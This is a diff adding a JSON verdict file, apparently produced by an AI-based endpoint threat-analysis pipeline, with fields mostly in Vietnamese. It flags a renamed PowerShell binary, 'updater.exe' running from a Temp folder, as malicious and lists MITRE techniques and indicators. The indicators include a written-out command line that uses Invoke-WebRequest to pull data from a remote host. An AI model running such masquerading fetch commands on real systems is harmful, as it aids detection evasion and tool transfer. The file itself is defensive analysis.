@@ -1,0 +1,75 @@
+{
+  "model": "gemini-3.1-flash-lite",
+  "seed_key": "DESKTOP-6QEU3ND|{34310ace-0e5b-6b04-a600-000000000d00}",
+  "seed_score": 10,
+  "usage": {
+    "input_tokens": 6621,
+    "output_tokens": 1782
+  },
+  "verdict": "malicious",
+  "confidence": "high",
+  "summary": "Process updater.exe được phát hiện là một bản sao đã đổi tên của powershell.exe thực thi từ thư mục tạm. Tiến trình này thực hiện kết nối mạng ra ngoài để tải về tài nguyên trái phép, cho thấy hành vi giả mạo nhằm né tránh sự giám sát.",
+  "attack_chain": [
+    "P5 (powershell.exe) khởi tạo P6 (updater.exe) từ thư mục Temp",
+    "P6 (updater.exe) thực thi lệnh Invoke-WebRequest để kết nối tới địa chỉ IP từ xa 192.168.150.1"
+  ],
+  "benign_explanations": [
+    "Các chương trình hợp lệ có thể sử dụng cơ chế cập nhật tự động bằng cách đặt tên file thực thi là updater.exe trong các thư mục người dùng."
+  ],
+  "techniques": [
+    {
+      "id": "T1036.003",
+      "name": "Masquerading: Rename System Utilities",
+      "evidence": "P6 (updater.exe) có cùng sha256 với P5 (powershell.exe) nhưng được đổi tên."
+    },
+    {
+      "id": "T1071.001",
+      "name": "Application Layer Protocol: Web Protocols",
+      "evidence": "P6 (updater.exe) sử dụng PowerShell để thực hiện kết nối HTTP qua cổng 8000."
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "evidence": "P6 (updater.exe) thực hiện lệnh Invoke-WebRequest để tải dữ liệu từ địa chỉ IP 192.168.150.1."
+    }
+  ],
+  "iocs": [
+    {
+      "type": "file_path",
+      "value": "C:\\Users\\REM\\AppData\\Local\\Temp\\updater.exe",
+      "process": "P6",
+      "note": "File thực thi giả danh nằm trong thư mục Temp.",
+      "grounded": true,
+      "specific": true
+    },
+    {
+      "type": "command_line",
+      "value": "\"C:\\Users\\REM\\AppData\\Local\\Temp\\updater.exe\" -c \"Invoke-WebRequest http://192.168.150.1:8000 -UseBasicParsing | Out-Null\"",
+      "process": "P6",
+      "note": "Câu lệnh dùng để tải dữ liệu từ server điều khiển.",
+      "grounded": true,
+      "specific": true
+    },
+    {
+      "type": "ip",
+      "value": "192.168.150.1",
+      "process": "P6",
+      "note": "Địa chỉ IP máy chủ điều khiển (C2).",
+      "grounded": true,
+      "specific": true
+    },
+    {
+      "type": "sha256",
+      "value": "b4e7bc24bf3f5c3da2eb6e9ec5ec10f90099defa91b820f2f3fc70dd9e4785c4",
+      "process": "P6",
+      "note": "Hash của file thực thi powershell bị đổi tên.",
+      "grounded": true,
+      "specific": false
+    }
+  ],
+  "warnings": [
+    "IoC không đặc trưng (hash dùng chung với tiến trình hợp lệ/khác tên): sha256 = b4e7bc24bf3f5c3da2eb6e9ec5ec10f90099defa91b820f2f3fc70dd9e4785c4",
+    "IoC không đặc trưng (hash dùng chung với tiến trình hợp lệ/khác tên): sha256 = b4e7bc24bf3f5c3da2eb6e9ec5ec10f90099defa91b820f2f3fc70dd9e4785c4",
+    "IoC không đặc trưng (hash dùng chung với tiến trình hợp lệ/khác tên): sha256 = b4e7bc24bf3f5c3da2eb6e9ec5ec10f90099defa91b820f2f3fc70dd9e4785c4"
+  ]
+}
